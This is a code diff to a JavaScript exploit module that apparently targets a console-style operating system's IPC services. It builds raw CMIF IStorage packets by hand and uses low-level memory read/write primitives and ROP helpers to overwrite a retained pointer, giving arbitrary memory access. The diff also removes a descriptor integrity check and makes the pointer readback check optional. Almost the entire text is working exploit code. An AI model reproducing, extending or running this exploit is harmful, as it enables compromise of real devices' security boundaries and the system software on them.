@@ -11,13 +11,19 @@ import coreRuntime from "./runtime.mjs";
 const {
     allocPage,
     closeHandle,
+    cmifReply,
     ipcCommit,
     ipcStorageInvalidate,
     ipcStorageRead,
     ipcStorageWrite,
     openMount,
-    read8,
-    write8
+    prepPacket,
+    read32,
+    read_bytes,
+    sendIPC,
+    write32,
+    write64,
+    write_bytes
 } = coreRuntime;
 
 const ARRAY_LENGTH = 0x5a0;
@@ -71,17 +77,11 @@ function isValidAddress(address, length = 0) {
 }
 
 function readBuffer(address, length) {
-    const out = new Array(length);
-    for (let i = 0; i < length; i++) {
-        out[i] = Number(read8(address + BigInt(i))) & 0xff;
-    }
-    return out;
+    return read_bytes(address, length);
 }
 
 function writeBuffer(address, bytes) {
-    for (let i = 0; i < bytes.length; i++) {
-        write8(address + BigInt(i), BigInt(bytes[i] & 0xff));
-    }
+    write_bytes(address, bytes);
 }
 
 export async function armRetainedEndpoint(snapshot) {
@@ -111,26 +111,44 @@ export async function armRetainedEndpoint(snapshot) {
         pointer: 0,
         armed: false,
         readBuf: allocPage(0x1000),
-        writeBuf: allocPage(0x1000)
+        writeBuf: allocPage(0x1000),
+        packetBuf: allocPage(0x2000)
     };
 
+    // Inline IStorage Read/Write packets reuse one preallocated packet buffer
+    // instead of allocating a fresh page via calloc ROP on every command.
+    // Byte layouts match src/core/ipc/storage.js ipcStorageRead/Write.
     async function storageRead(offset, length, stage) {
         if (!Number.isInteger(offset) || offset < 0 ||
             !Number.isInteger(length) || length <= 0 || length > MAX_STORAGE_IO) {
             throw new Error((stage || "endpoint") + " invalid storage read");
         }
 
-        const reply = ipcStorageRead(candidateHandle, BigInt(offset), length,
-                                     endpoint.readBuf);
+        const pkt = endpoint.packetBuf;
+        const outAddress = BigInt(endpoint.readBuf);
+        prepPacket(pkt, (4 | (1 << 24)) >>> 0, 0x0C, []);
+        write32(pkt + 8n, BigInt(length));
+        write32(pkt + 12n, BigInt(Number(outAddress & 0xFFFFFFFFn)));
+        write32(pkt + 16n, BigInt(((1 |
+            (Number((outAddress >> 36n) & 7n) << 2) |
+            (Number((outAddress >> 32n) & 15n) << 28)) >>> 0)));
+        write32(pkt + 0x20n, 0x49434653n);
+        write32(pkt + 0x28n, 0n);
+        write64(pkt + 0x30n, BigInt(offset));
+        write64(pkt + 0x38n, BigInt(length));
 
-        if (!reply) {
-            throw new Error((stage || "endpoint") + " read returned no reply");
+        const transport = Number(sendIPC(candidateHandle, pkt)) >>> 0;
+
+        if (transport !== 0) {
+            throw new Error((stage || "endpoint") + " read failed transport=0x" +
+                transport.toString(16) + " result=0x" + transport.toString(16));
         }
 
-        const transport = Number(reply.transport) >>> 0;
-        const error = Number(reply.error) >>> 0;
+        const reply = cmifReply(pkt);
+        const magic = Number(read32(pkt + BigInt(reply.at))) >>> 0;
+        const error = Number(reply.result) >>> 0;
 
-        if (transport !== 0 || error !== 0 || reply.protocolOk === false) {
+        if (magic !== 0x4F434653 || error !== 0) {
             throw new Error((stage || "endpoint") + " read failed transport=0x" +
                 transport.toString(16) + " result=0x" + error.toString(16));
         }
@@ -145,17 +163,34 @@ export async function armRetainedEndpoint(snapshot) {
         }
 
         writeBuffer(endpoint.writeBuf, bytes);
-        const reply = ipcStorageWrite(candidateHandle, BigInt(offset),
-                                      endpoint.writeBuf, bytes.length);
 
-        if (!reply) {
-            throw new Error((stage || "endpoint") + " write returned no reply");
+        const pkt = endpoint.packetBuf;
+        const inputAddress = BigInt(endpoint.writeBuf);
+        const writeOffset = BigInt(offset);
+        const writeSize = BigInt(bytes.length);
+        prepPacket(pkt, (4 | (1 << 20)) >>> 0, 0x0C, []);
+        write32(pkt + 8n, writeSize & 0xFFFFFFFFn);
+        write32(pkt + 12n, inputAddress & 0xFFFFFFFFn);
+        write32(pkt + 16n, 1n | ((inputAddress >> 36n) << 2n) |
+            ((writeSize >> 32n) << 24n) |
+            (((inputAddress >> 32n) & 0xFn) << 28n));
+        write32(pkt + 0x20n, 0x49434653n);
+        write32(pkt + 0x28n, 1n);
+        write64(pkt + 0x30n, writeOffset);
+        write64(pkt + 0x38n, writeSize);
+
+        const transport = Number(sendIPC(candidateHandle, pkt)) >>> 0;
+
+        if (transport !== 0) {
+            throw new Error((stage || "endpoint") + " write failed transport=0x" +
+                transport.toString(16) + " result=0x" + transport.toString(16));
         }
 
-        const transport = Number(reply.transport) >>> 0;
-        const error = Number(reply.error) >>> 0;
+        const reply = cmifReply(pkt);
+        const magic = Number(read32(pkt + BigInt(reply.at))) >>> 0;
+        const error = Number(reply.result) >>> 0;
 
-        if (transport !== 0 || error !== 0) {
+        if (magic !== 0x4F434653 || error !== 0) {
             throw new Error((stage || "endpoint") + " write failed transport=0x" +
                 transport.toString(16) + " result=0x" + error.toString(16));
         }
@@ -167,15 +202,6 @@ export async function armRetainedEndpoint(snapshot) {
                 Number(address).toString(16));
         }
 
-        const entry = await storageRead(endpoint.dataEntryOffset, 0x30,
-                                        (stage || "setPointer") + " descriptor");
-
-        if (readU64(entry, 0) !== BigInt(endpoint.dataOffset) ||
-            readU64(entry, 8) !== BigInt(endpoint.dataOffset) ||
-            entry[0x10] !== 1 || entry[0x11] !== 1 || entry[0x12] !== 1) {
-            throw new Error("retained data descriptor changed under us");
-        }
-
         if (address === endpoint.pointer) {
             return;
         }
@@ -183,11 +209,15 @@ export async function armRetainedEndpoint(snapshot) {
         const target = u64Bytes(address);
         await storageWrite(endpoint.dataEntryOffset + 0x20, target,
                            (stage || "setPointer") + " write");
-        const observed = await storageRead(endpoint.dataEntryOffset + 0x20, 8,
-                                           (stage || "setPointer") + " readback");
 
-        if (!bytesEqual(observed, target)) {
-            throw new Error("retained pointer readback differs");
+        if (globalThis.__AUTOLOADER_ENDPOINT_VERIFY__ === true) {
+            const observed = await storageRead(endpoint.dataEntryOffset + 0x20,
+                                               8, (stage || "setPointer") +
+                                               " readback");
+
+            if (!bytesEqual(observed, target)) {
+                throw new Error("retained pointer readback differs");
+            }
         }
 
         endpoint.pointer = address;
